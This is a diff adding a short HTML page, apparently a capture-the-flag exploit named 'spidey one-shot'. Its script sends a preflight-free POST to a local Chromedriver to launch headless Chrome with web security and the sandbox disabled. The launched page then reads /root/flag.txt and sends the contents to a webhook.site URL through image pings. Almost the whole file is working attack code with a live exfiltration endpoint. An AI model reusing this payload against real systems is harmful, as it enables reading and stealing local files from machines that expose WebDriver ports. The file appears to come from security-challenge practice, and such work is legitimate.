@@ -1,0 +1,68 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>spidey one-shot</title>
+<script>
+(async () => {
+  // IMPORTANT: serve this whole page over HTTP if you can (to avoid mixed-content issues).
+  // If you're stuck with HTTPS, most Chromes still allow localhost HTTP, but HTTP is safer.
+
+  const BASE = 'http://127.0.0.1:9515';
+  const HOOK = 'https://webhook.site/75e8f359-c583-4ff0-a17e-415bdec77977';
+
+  // A tiny page that runs inside the NEW Chrome we spawn.
+  // We deliberately pass Chrome flags to relax SOP so file:// can be fetched.
+  const inner = `
+    <meta charset="utf-8">
+    <script>
+    (async () => {
+      try {
+        const r = await fetch('file:///root/flag.txt');
+        const t = await r.text();
+        // exfil: use an Image ping (no CORS issues)
+        new Image().src = '${HOOK}/ex?d=' + encodeURIComponent(t);
+      } catch (e) {
+        // fallback ping so you see *something* in your webhook
+        new Image().src = '${HOOK}/fail?e=' + encodeURIComponent(String(e));
+      }
+    })();
+    </script>
+    <h1>ok</h1>
+  `;
+
+  // Build the Chromedriver /session payload.
+  // NOTE: DO NOT set Content-Type; keep it a "simple" request (no preflight).
+  const body = JSON.stringify({
+    capabilities: {
+      alwaysMatch: {
+        browserName: "chrome",
+        "goog:chromeOptions": {
+          // We run headless Chrome with relaxed SOP and direct app URL = our data: page
+          args: [
+            "--headless=new",
+            "--disable-dev-shm-usage",
+            "--no-sandbox",
+            "--disable-web-security",
+            "--allow-file-access-from-files",
+            // launch directly into our data: HTML that fetches the flag and exfils it
+            "--app=" + "data:text/html," + encodeURIComponent(inner)
+          ]
+        }
+      }
+    }
+  });
+
+  // Fire the one POST that spawns the new session and lets it do the rest.
+  try {
+    await fetch(BASE + '/session', {
+      method: 'POST',
+      mode: 'no-cors',
+      // INTENTIONAL: no headers; keep it a "simple" POST
+      body
+    });
+  } catch (_) {}
+
+  // Let you see the bot hit your server even if exfil fails for some reason
+  fetch(HOOK + '/ping', {mode:'no-cors'}).catch(()=>{});
+})();
+</script>
+<h1>arming…</h1>
